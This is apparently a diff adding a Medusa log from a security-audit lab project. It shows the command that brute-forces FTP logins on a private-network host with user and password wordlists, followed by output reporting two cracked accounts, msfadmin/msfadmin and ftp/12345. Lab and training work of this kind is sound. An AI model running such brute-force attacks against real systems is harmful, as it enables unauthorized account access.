@@ -1,0 +1,5 @@
+Medusa v.2.3 (2026-11-27 18:13:21)
+# medusa -h 192.168.56.102 -U /home/lorenzo/auditoria-seguran[C3][A7]a/wordlists/user.txt -P /home/lorenzo/auditoria-seguran[C3][A7]a/wordlists/pass.txt -M ftp -t 6 -O /home/lorenzo/auditoria-seguran[C3][A7]a/results/medusa_ftp.txt 
+2026-11-27 18:13:24 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS]
+2026-11-27 18:13:27 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: ftp Password: 12345 [SUCCESS]
+# Medusa has finished (2026-11-27 18:13:31).
